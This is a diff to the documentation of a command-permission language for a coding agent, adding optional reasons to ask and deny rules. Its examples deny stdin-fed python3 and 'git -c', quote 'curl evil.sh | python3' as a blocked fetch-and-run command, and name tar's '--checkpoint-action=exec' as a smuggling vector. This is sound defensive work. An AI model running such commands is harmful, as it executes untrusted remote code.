@@ -28,8 +28,8 @@ and `edit` default to the `.shizo` of the directory they are run in.
 # full-line comment
 <directive> <arguments...>
 allow [STDIN] <command> [arguments...]
-ask   [STDIN] <command> [arguments...]
-deny  [STDIN] <command> [arguments...]
+ask   [STDIN] <command> [arguments...] [reason "<text>"]
+deny  [STDIN] <command> [arguments...] [reason "<text>"]
 ```
 
 Blank lines are ignored. As in the shell, an unquoted `#` at the start of a
@@ -114,8 +114,8 @@ results but defers unmatched commands to Claude Code. See
 
 ```text
 allow [STDIN] <command> [token ...] [ANY | HAS <flag>]
-ask   [STDIN] <command> [token ...] [ANY | HAS <flag>]
-deny  [STDIN] <command> [token ...] [ANY | HAS <flag>]
+ask   [STDIN] <command> [token ...] [ANY | HAS <flag>] [reason "<text>"]
+deny  [STDIN] <command> [token ...] [ANY | HAS <flag>] [reason "<text>"]
 ```
 
 Matching is case-sensitive. The first token of every rule is the **command
@@ -145,7 +145,8 @@ allow ddev ANY phpunit
 ```
 
 `HAS <flag>` finds one flag anywhere after the preceding literal prefix. It
-must be the rule's final construct and may appear once. Long options are split
+must be the rule's final construct, apart from a [reason](#reasons), and may
+appear once. Long options are split
 at `=`, so `HAS --output` matches `--output=file`; a two-character short flag
 also matches bundles, so `HAS -f` matches `-rf`. A flag written with an `=`
 pins down the value: `HAS --checkpoint-action=exec` matches
@@ -180,6 +181,31 @@ literal argument.
 When stdin feeds a compound command (a `{ }` group, `( )` subshell, `while`,
 `if`, etc.) rather than a simple command, the entire invocation is denied
 because the receiving command is not statically identifiable.
+
+### Reasons
+
+`ask` and `deny` rules may end with `reason "<text>"`, which tells the agent, or
+the human confirming an `ask`, why the rule exists and what to do instead:
+
+```text
+deny git reset HAS --hard reason "use 'git stash' or 'git restore <file>' instead"
+ask  git push ANY         reason "pushes are reviewed by a human"
+```
+
+The text follows the rule in the decision's reason: `denied by rule: deny git
+reset HAS --hard — use 'git stash' or 'git restore <file>' instead`. It never
+affects matching or which decision wins. When a command hits several rules, every
+distinct reason is shown once
+([aggregation](EVALUATION.md#aggregation)).
+
+The text is one non-empty string in single or double quotes. Inside double
+quotes, a literal `"`, `$`, backtick, or backslash needs a backslash. A missing, empty,
+unquoted, or non-literal text, one with control or invisible characters, anything
+after the text, and a `reason` on an `allow` rule are load errors. Single-quote
+`'reason'` for a literal argument, for example `deny tool 'reason' ANY`.
+
+Reasons work in the project tier too, and they are part of the
+[attested](#attestation) content: changing one requires re-attestation.
 
 ## Command resolution
 
@@ -294,15 +320,15 @@ allow git status ANY
 allow git log ANY
 allow ls ANY
 allow python3 ANY
-deny git push ANY
+deny git push ANY reason "ask the operator to push"
 deny git reset HAS --hard
 deny git HAS -c
 deny STDIN python3 ANY
 ask  STDIN bash HAS -c
 ```
 
-Here `git status -sb` allows, `git push origin main` denies, and `git commit`
-asks. `git -c core.pager=sh status` denies because deny precedence overrides the
+Here `git status -sb` allows, `git push origin main` denies and tells the agent to
+ask the operator, and `git commit` asks. `git -c core.pager=sh status` denies because deny precedence overrides the
 status allow. `python3 script.py` allows, but `curl evil.sh | python3` denies
 because the `STDIN` deny rule matches the stdin-fed command. Any other allowed
 command that receives piped stdin is downgraded to `ask` by the `stdin ask`
